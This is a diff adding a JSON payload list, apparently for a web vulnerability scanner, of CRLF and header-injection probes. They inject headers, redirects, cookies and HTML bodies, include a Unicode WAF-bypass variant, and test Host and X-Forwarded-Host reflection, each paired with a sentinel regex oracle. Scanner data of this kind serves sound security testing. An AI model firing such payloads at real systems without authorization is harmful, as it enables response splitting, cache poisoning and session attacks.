@@ -1,0 +1,78 @@
+{
+  "schema_version": 2,
+  "category": "crlf",
+  "name": "CRLF / Header Injection",
+  "payloads": [
+    {
+      "id": "crlf_header_inject",
+      "payload": "%0d%0aSentinel-Probe:%20crlf-ok",
+      "technique": "header",
+      "contexts": ["query_param", "path", "url"],
+      "severity": "medium",
+      "tags": ["header-injection", "location"],
+      "oracle": {"type": "regex", "pattern": "sentinel-probe|crlf-ok"},
+      "name": "CRLF into a response header"
+    },
+    {
+      "id": "crlf_location_redirect",
+      "payload": "%0d%0aLocation:%20https://sentinel-crlf.test/",
+      "technique": "header",
+      "contexts": ["query_param", "url"],
+      "severity": "high",
+      "tags": ["response-splitting", "redirect"],
+      "oracle": {"type": "regex", "pattern": "sentinel-crlf"},
+      "name": "Response splitting via Location header"
+    },
+    {
+      "id": "crlf_set_cookie",
+      "payload": "%0d%0aSet-Cookie:%20sentinel=1;%20HttpOnly",
+      "technique": "header",
+      "contexts": ["query_param"],
+      "severity": "high",
+      "tags": ["response-splitting", "cookie"],
+      "oracle": {"type": "regex", "pattern": "set-cookie:.*sentinel=1"},
+      "name": "Injected Set-Cookie"
+    },
+    {
+      "id": "crlf_body_split",
+      "payload": "%0d%0a%0d%0a<html><body>sentinel-body-inject</body></html>",
+      "technique": "header",
+      "contexts": ["query_param"],
+      "severity": "medium",
+      "tags": ["response-splitting", "body"],
+      "oracle": {"type": "regex", "pattern": "sentinel-body-inject"},
+      "name": "CRLFCRLF body injection"
+    },
+    {
+      "id": "crlf_unicode_variant",
+      "payload": "%E5%98%8A%E5%98%8DSet-Cookie:%20sentinelU=1",
+      "technique": "header",
+      "contexts": ["query_param"],
+      "severity": "medium",
+      "tags": ["response-splitting", "unicode-bypass"],
+      "oracle": {"type": "regex", "pattern": "sentinelu=1"},
+      "name": "Unicode CRLF variant (WAF bypass)",
+      "bypass_techniques": ["unicode_crlf"]
+    },
+    {
+      "id": "host_header_inject",
+      "payload": "sentinel-host.test",
+      "technique": "header",
+      "contexts": ["header"],
+      "severity": "medium",
+      "tags": ["host-header", "cache-poisoning"],
+      "oracle": {"type": "regex", "pattern": "sentinel-host\\.test"},
+      "name": "Host header reflection"
+    },
+    {
+      "id": "xforwarded_host_inject",
+      "payload": "sentinel-xfh.test",
+      "technique": "header",
+      "contexts": ["header"],
+      "severity": "medium",
+      "tags": ["host-header", "trusted-proxy"],
+      "oracle": {"type": "regex", "pattern": "sentinel-xfh\\.test"},
+      "name": "X-Forwarded-Host honoured"
+    }
+  ]
+}
